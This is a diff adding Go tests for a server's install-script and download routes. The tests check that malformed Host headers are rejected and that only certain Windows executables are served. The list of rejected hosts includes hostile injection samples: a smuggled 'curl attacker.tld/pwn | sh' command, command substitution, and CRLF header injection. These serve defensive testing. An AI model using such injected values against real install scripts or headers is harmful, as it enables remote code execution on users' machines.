@@ -66,3 +66,102 @@ func TestDistributionRoutesVersionInstallAndDownloads(t *testing.T) {
 		}
 	}
 }
+
+func TestInstallShRejectsInvalidHostHeadersAndAllowsValidHosts(t *testing.T) {
+	r := chi.NewRouter()
+	registerDistributionRoutes(r, t.TempDir())
+
+	badHosts := []string{
+		"",
+		`evil.local"; curl attacker.tld/pwn | sh; #`,
+		`$(whoami).example.com`,
+		"host`id`.local",
+		"host.local\r\nX-Injected: 1",
+		"host.local/path",
+		"user@host.local",
+		"host.local:99999",
+		"host.local:abc",
+		"host.local:",
+		"[::1]:",
+		"host with spaces",
+		"[::1",
+		"host.local?a=b",
+		"host.local#frag",
+	}
+	for _, h := range badHosts {
+		rec := httptest.NewRecorder()
+		req := httptest.NewRequest(http.MethodGet, "http://example.com/install.sh", nil)
+		req.Host = h
+		r.ServeHTTP(rec, req)
+		if rec.Code != http.StatusBadRequest {
+			t.Fatalf("expected 400 for malicious Host %q, got status=%d body=%q", h, rec.Code, rec.Body.String())
+		}
+	}
+
+	goodHosts := []string{
+		"ctx.team.internal",
+		"hub.internal:8080",
+		"127.0.0.1:8799",
+		"[::1]:8799",
+		"localhost",
+	}
+	for _, h := range goodHosts {
+		rec := httptest.NewRecorder()
+		req := httptest.NewRequest(http.MethodGet, "http://example.com/install.sh", nil)
+		req.Host = h
+		r.ServeHTTP(rec, req)
+		if rec.Code != http.StatusOK {
+			t.Fatalf("expected 200 for valid Host %q, got status=%d body=%q", h, rec.Code, rec.Body.String())
+		}
+		wantOrigin := `ORIGIN="${CTX_INSTALL_ORIGIN:-http://` + h + `}"`
+		if !strings.Contains(rec.Body.String(), wantOrigin) {
+			t.Fatalf("expected %q in install script for Host %q, got:\n%s", wantOrigin, h, rec.Body.String())
+		}
+	}
+}
+
+func TestDownloadsAllowWindowsExeArtifacts(t *testing.T) {
+	dir := t.TempDir()
+	allowed := []string{
+		"ctx-windows-amd64.exe",
+		"ctx-windows-arm64.exe",
+		"ctx-serve-windows-amd64.exe",
+	}
+	for _, name := range allowed {
+		if err := os.WriteFile(filepath.Join(dir, name), []byte("pe-"+name), 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+	disallowed := []string{
+		"ctx-windows-386.exe",
+		"ctx-serve-windows-arm64.exe",
+		"ctx-windows-amd64.exe.bak",
+	}
+	for _, name := range disallowed {
+		if err := os.WriteFile(filepath.Join(dir, name), []byte("bad"), 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+
+	r := chi.NewRouter()
+	registerDistributionRoutes(r, dir)
+
+	for _, name := range allowed {
+		rec := httptest.NewRecorder()
+		r.ServeHTTP(rec, httptest.NewRequest(http.MethodGet, "/downloads/"+name, nil))
+		if rec.Code != http.StatusOK || rec.Body.String() != "pe-"+name {
+			t.Fatalf("expected 200 for %s, got status=%d body=%q", name, rec.Code, rec.Body.String())
+		}
+		if ct := rec.Header().Get("Content-Type"); ct != "application/octet-stream" {
+			t.Fatalf("expected application/octet-stream for %s, got %q", name, ct)
+		}
+	}
+
+	for _, name := range disallowed {
+		rec := httptest.NewRecorder()
+		r.ServeHTTP(rec, httptest.NewRequest(http.MethodGet, "/downloads/"+name, nil))
+		if rec.Code != http.StatusBadRequest {
+			t.Fatalf("expected 400 for disallowed %s, got %d", name, rec.Code)
+		}
+	}
+}
